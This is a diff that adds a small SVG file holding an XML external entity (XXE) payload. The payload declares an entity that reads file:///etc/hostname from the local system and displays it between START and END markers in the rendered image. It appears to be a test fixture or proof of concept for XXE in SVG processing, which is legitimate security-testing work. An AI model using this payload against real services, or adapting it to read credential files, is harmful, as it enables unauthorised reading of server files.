@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/hostname">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="40000" height="200">
+<rect width="40000" height="200" fill="white"/>
+<text x="4" y="50" font-size="24" font-family="monospace" fill="black">START &xxe; END</text>
+</svg>
